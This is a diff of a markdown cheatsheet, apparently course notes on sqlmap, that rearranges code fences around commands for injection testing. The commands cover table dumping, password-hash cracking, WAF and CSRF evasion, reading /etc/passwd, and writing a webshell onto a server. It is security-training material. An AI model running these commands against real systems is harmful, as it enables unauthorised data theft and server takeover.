@@ -38,12 +38,16 @@ Automates everything covered manually in **SQL Injection Fundamentals** (17): de
 ## Tools & Commands
 Official module cheatsheet plus commands demonstrated across all sections:
 
-```
 ### Help
+
+```
 sqlmap -h                                                                       # basic help menu
 sqlmap -hh                                                                      # advanced help menu
+```
 
 ### Specifying the request
+
+```
 sqlmap -u "http://www.example.com/vuln.php?id=1" --batch                       # run unattended (GET parameter)
 sqlmap 'http://www.example.com/' --data 'uid=1&name=test'                      # POST request
 sqlmap 'http://www.example.com/' --data 'uid=1*&name=test'                     # POST, explicit injection point marker (*)
@@ -55,14 +59,20 @@ sqlmap -u www.target.com --data='id=1' --method PUT                             
 sqlmap ... --cookie="id=1*"                                                     # inject via a header/cookie value instead of a parameter
 sqlmap --random-agent ...                                                       # randomize User-Agent (evade default-signature blacklisting)
 sqlmap --mobile ...                                                             # imitate a smartphone User-Agent
+```
 
 ### Logging / verbosity / debugging
+
+```
 sqlmap -u "..." --parse-errors                                                 # print parsed DBMS error messages inline
 sqlmap -u "http://www.target.com/vuln.php?id=1" --batch -t /tmp/traffic.txt     # store all traffic to a file
 sqlmap -u "http://www.target.com/vuln.php?id=1" -v 6 --batch                    # set verbosity level (0-6; 6 = full real-time traffic)
 sqlmap -u "..." --proxy="http://127.0.0.1:8080"                                 # route all traffic through a proxy (e.g. Burp) for manual inspection
+```
 
 ### Payload tuning
+
+```
 sqlmap -u "www.example.com/?q=test" --prefix="%'))" --suffix="-- -"             # specify a payload prefix/suffix
 sqlmap -u www.example.com/?id=1 -v 3 --level=5                                  # extend tested boundaries/vectors (see [PAYLOAD] lines at -v 3+)
 sqlmap -u www.example.com/?id=1 --level=5 --risk=3                              # max level/risk (more injection points tested, more aggressive payloads, up to ~7865 payloads)
@@ -74,8 +84,11 @@ sqlmap -u "..." --technique=BEU                                                 
 sqlmap -u "..." --union-cols=17                                                 # manually specify known UNION column count
 sqlmap -u "..." --union-char='a'                                                # override default NULL/integer UNION filler value
 sqlmap -u "..." --union-from=users                                              # supply a required FROM appendix (e.g. for Oracle)
+```
 
 ### Database enumeration
+
+```
 sqlmap -u "http://www.example.com/?id=1" --banner --current-user --current-db --is-dba    # basic DB fingerprint/enum
 sqlmap -u "http://www.example.com/?id=1" --tables -D testdb                                # table enumeration
 sqlmap -u "http://www.example.com/?id=1" --dump -T users -D testdb                         # dump a whole table
@@ -90,8 +103,11 @@ sqlmap -u "http://www.example.com/?id=1" --search -T user                       
 sqlmap -u "http://www.example.com/?id=1" --search -C pass                                  # search for matching column names
 sqlmap -u "http://www.example.com/?id=1" --passwords --batch                               # dump DB-user credential tables + attempt to crack hashes
 sqlmap -u "http://www.example.com/?id=1" --all --batch                                     # full automated enumeration of everything (slow, review output manually)
+```
 
 ### Bypassing protections
+
+```
 sqlmap -u "http://www.example.com/" --data="id=1&csrf-token=WfF1szMUHhiokx9AHFply5L2xAOfjRkE" --csrf-token="csrf-token"   # handle anti-CSRF tokens automatically
 sqlmap -u "http://www.example.com/?id=1&rp=29125" --randomize=rp --batch                    # send a fresh random value for a parameter each request
 sqlmap -u "http://www.example.com/?id=1&h=c4ca4238a0b923820dcc509a6f75849b" --eval="import hashlib; h=hashlib.md5(id).hexdigest()" --batch   # recompute a calculated/derived parameter per request
@@ -102,8 +118,11 @@ sqlmap -u "..." --skip-waf                                                      
 sqlmap --list-tampers                                                                        # list all available tamper scripts (WAF/filter evasion)
 sqlmap -u "..." --tamper=between,randomcase                                                 # chain tamper scripts (priority-ordered automatically)
 sqlmap -u "..." --chunked                                                                   # use HTTP chunked transfer-encoding to split blacklisted keywords
+```
 
 ### Privileges and file system access
+
+```
 sqlmap -u "http://www.example.com/case1.php?id=1" --is-dba                                  # check for DBA (admin) privileges
 sqlmap -u "http://www.example.com/?id=1" --file-read "/etc/passwd"                           # read a local file via the DB
 sqlmap -u "http://www.example.com/?id=1" --file-write "shell.php" --file-dest "/var/www/html/shell.php"   # write a file (e.g. webshell) via the DB
